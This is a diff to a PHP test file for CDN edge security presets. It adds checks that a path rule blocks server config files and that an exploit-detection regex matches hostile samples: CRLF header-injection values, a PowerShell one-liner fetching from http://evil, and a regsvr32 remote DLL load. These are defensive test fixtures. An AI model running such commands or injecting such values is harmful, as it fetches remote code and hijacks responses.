@@ -702,6 +702,12 @@ ext_check('CDN 边缘路径拦截 error_log/php_errorlog/debug.log 日志文件'
 	&& preg_match($cdnPathsRe, '/php_errorlog') === 1
 	&& preg_match($cdnPathsRe, '/debug.log') === 1
 	&& preg_match($cdnPathsRe, '/normal/log') === 0);
+ext_check('CDN 边缘路径拦截 php.ini/nginx.conf/httpd.conf 服务配置',
+	$cdnPathsRe !== ''
+	&& preg_match($cdnPathsRe, '/php.ini') === 1
+	&& preg_match($cdnPathsRe, '/nginx.conf') === 1
+	&& preg_match($cdnPathsRe, '/httpd.conf') === 1
+	&& preg_match($cdnPathsRe, '/normal/app.conf') === 0);
 	$cdnUpload = isset($edgeChains['secpreset_cdn_upload_v1']) ? $edgeChains['secpreset_cdn_upload_v1'] : null;
 	$cdnUploadFile = is_array($cdnUpload) && isset($cdnUpload['models']['mark_post_file']['filename'])
 		? strval($cdnUpload['models']['mark_post_file']['filename']) : '';
@@ -911,6 +917,14 @@ ext_check('CDN 漏洞利用规则同步覆盖 socat/解释器 -c/-e 与 Windows 
 	&& preg_match($cdnExploitRe, 'regsvr32 /s /u http://evil/a.dll') === 1
 	&& preg_match($cdnExploitRe, 'wmic process call create calc') === 1
 	&& preg_match($cdnExploitRe, 'normal-value') === 0);
+ext_check('CDN 漏洞利用规则同步覆盖孤立 CR/LF 头注入与 PowerShell -c/-Command',
+	$cdnExploitVal !== ''
+	&& preg_match($cdnExploitRe, 'foo%0aSet-Cookie:x') === 1
+	&& preg_match($cdnExploitRe, 'foo%0dLocation:http://evil') === 1
+	&& preg_match($cdnExploitRe, 'foo%0aContent-Type:text/html') === 1
+	&& preg_match($cdnExploitRe, 'powershell -nop -c iwr http://evil/a') === 1
+	&& preg_match($cdnExploitRe, 'pwsh -Command Write-Host 1') === 1
+	&& preg_match($cdnExploitRe, 'normal-value') === 0);
 	$respMount = null;
 	$respTable = false;
 	foreach ($GLOBALS['ext_edge_calls'] as $call) {
@@ -980,7 +994,7 @@ ext_check('CDN 全局响应链补充 HSTS 防明文降级劫持',
 	&& strpos($edgeHardChain['models']['mark_add_header#hsts']['val'], 'max-age=31536000') !== false
 	&& intval($edgeHardChain['models']['mark_add_header#hsts']['force']) === 0);
 	ext_check('CDN 边缘预设写入版本标记用于后续升级迁移',
-		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v17']));
+		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v18']));
 
 	/* 模拟旧版边缘链（缺版本标记、旧规则内容）：再次应用应 editChain 刷新并触发同步 */
 	unset($GLOBALS['ext_edge_state']['tables']['!sec_cdn_edge_meta']);
@@ -1011,7 +1025,7 @@ ext_check('CDN 全局响应链补充 HSTS 防明文降级劫持',
 		&& in_array('!sec_cdn_edge:secpreset_cdn_upload_v1', $editSeen, true)
 		&& in_array('!sec_cdn_edge_resp:secpreset_cdn_resp_hardening_v1', $editSeen, true)
 		&& strpos($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge']['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'], '%2e%2e') !== false
-		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v17'])
+		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v18'])
 		&& isset($rm['edge']['upload'], $rm['edge']['req_nocache'], $rm['edge']['exploit'], $rm['edge']['resp_hardening'])
 		&& count($rm['edge']) === 16
 		&& $syncMig === 1);
@@ -1154,6 +1168,11 @@ ext_check('安全页文案说明 socat/LOLBins/error_log 与 Front-End-Https 校
 	&& strpos($tpl, 'mshta') !== false
 	&& strpos($tpl, 'Front-End-Https') !== false
 	&& strpos($tpl, 'error_log') !== false);
+ext_check('安全页文案说明版本注释 SQL/CRLF 头注入/PowerShell -c 与配置文件暴露',
+	strpos($tpl, 'nginx.conf') !== false
+	&& strpos($tpl, 'PowerShell -c') !== false
+	&& strpos($tpl, '%0a') !== false
+	&& strpos($tpl, '/*!50000') !== false);
 $bindApi = (string) @file_get_contents($web . '/framework/api/bind.api.php');
 ext_check('BIND 生成器接入预设渲染与在线应用（含校验/重载）',
 	strpos($bindApi, 'public function renderNamedConf') !== false
